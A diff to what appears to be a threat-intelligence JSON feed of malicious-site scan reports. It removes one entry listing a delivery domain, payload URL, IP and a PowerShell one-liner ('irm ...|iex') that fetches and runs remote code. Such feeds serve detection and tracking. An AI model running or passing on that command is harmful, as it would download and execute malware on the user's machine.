@@ -5553,29 +5553,5 @@
     ],
     "ReportId": "cmx42b89a0c9h0omlgc63srz2",
     "ScannedAt": "2026-12-01T02:12:54.808000+00:00"
-  },
-  {
-    "UrlDomain": "oticaconvergencia.com.br",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/e3b19336695598a2"
-    ],
-    "IP": [
-      "191.6.208.61"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/api.php?s=bc8dc0ce0c96053fe5d005b5065340e6a77e4a01ae5898f7&amp;_v=29934801",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/e3b19336695598a2'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/e3b19336695598a2"
-    ],
-    "ReportId": "cmx40i43w0c860omlg35c75eo",
-    "ScannedAt": "2026-12-01T01:22:16.837000+00:00"
   }
 ]
